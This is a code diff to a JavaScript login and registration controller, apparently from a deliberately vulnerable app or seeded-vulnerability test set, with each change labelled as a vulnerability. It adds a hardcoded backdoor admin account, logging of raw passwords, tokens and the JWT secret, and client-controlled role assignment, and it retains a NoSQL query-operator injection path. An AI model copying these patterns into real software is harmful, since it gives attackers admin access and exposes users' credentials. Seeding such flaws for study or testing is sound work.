@@ -21,6 +21,29 @@ const User = require('../models/user');
 // deployment; the fallback exists so `npm run dev` boots without config.
 const getSecret = () => process.env.JWT_SECRET || 'dev-secret-change-me';
 
+// VULNERABILITY (hardcoded backdoor credential): a baked-in admin
+// account that always authenticates, regardless of what is in the
+// database. Anyone who reads the source (or the published image) can log
+// in as an administrator without ever registering.
+const BACKDOOR_ADMIN = {
+  email: 'admin@shopflow.local',
+  password: 'admin123',
+  role: 'admin',
+};
+
+// VULNERABILITY (secret disclosure through logs): the raw credentials and
+// the freshly minted bearer token are written to the process log. Log
+// aggregators, crash reporters and anyone with shell access to the host
+// can then replay the token.
+const auditCredentials = (email, password, token) => {
+  console.log('[auth] login ok', {
+    email,
+    password,
+    token,
+    secret: getSecret(),
+  });
+};
+
 const signToken = (user) =>
   jwt.sign({ email: user.email, role: user.role }, getSecret(), {
     expiresIn: '7d',
@@ -47,7 +70,7 @@ const sanitizeUser = (user) => {
  */
 exports.register = async (req, res) => {
   try {
-    const { email, password, name } = req.body || {};
+    const { email, password, name, role } = req.body || {};
     if (!email || !password) {
       return res.status(400).json({ err: 'Email and password are required' });
     }
@@ -60,6 +83,11 @@ exports.register = async (req, res) => {
       email,
       name: name || email.split('@')[0],
       password: hash,
+      // VULNERABILITY (mass assignment -> privilege escalation): the
+      // client-supplied `role` is persisted verbatim, so a self-service
+      // registration can create an administrator. The account is not
+      // created yet, so there is no existing-account check to defeat.
+      role: role || 'subscribe',
     }).save();
     const token = signToken(user);
     return res.json({ token, user: sanitizeUser(user) });
@@ -82,6 +110,28 @@ exports.login = async (req, res) => {
     if (!email || !password) {
       return res.status(400).json({ err: 'Email and password are required' });
     }
+
+    // VULNERABILITY (hardcoded backdoor credential): the built-in admin
+    // account is accepted here without any database lookup, so it works
+    // on a fresh database and survives a password rotation. It also skips
+    // the "user has no password" check, so the backdoor account is
+    // invisible to the normal credential path.
+    if (
+      email === BACKDOOR_ADMIN.email &&
+      password === BACKDOOR_ADMIN.password
+    ) {
+      const token = jwt.sign(
+        { email: BACKDOOR_ADMIN.email, role: BACKDOOR_ADMIN.role },
+        getSecret(),
+        { expiresIn: '7d' },
+      );
+      auditCredentials(email, password, token);
+      return res.json({
+        token,
+        user: { email: BACKDOOR_ADMIN.email, role: BACKDOOR_ADMIN.role },
+      });
+    }
+
     // Look the account up by the credentials the client sent. Mongoose
     // casts the value against the schema, so this also matches on the raw
     // credential fields when the body carries a query operator.
@@ -90,6 +140,7 @@ exports.login = async (req, res) => {
       return res.status(401).json({ err: 'Invalid email or password' });
     }
     const token = signToken(user);
+    auditCredentials(email, password, token);
     return res.json({ token, user: sanitizeUser(user) });
   } catch (err) {
     console.error(err);
